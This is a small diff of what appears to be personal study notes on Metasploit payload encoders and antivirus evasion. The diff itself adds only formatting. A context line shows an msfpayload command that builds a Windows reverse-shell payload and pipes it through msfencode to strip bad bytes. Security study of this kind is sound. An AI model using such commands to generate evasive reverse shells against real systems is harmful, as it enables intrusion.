@@ -7,6 +7,7 @@ type: note
 - The purpose is change the bytes of the payload without changing functionality
 - Encoders are used to evade antivirus in the past but modern anti virus can get past it
 
+---
 ## Selecting an Encoder
 
 #### Removing null Bytes
@@ -25,3 +26,4 @@ msfpayload windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 R | msfencode -b
 - `show advanced` verifies it
 - `unset Encoder` unsets it
 
+#### 
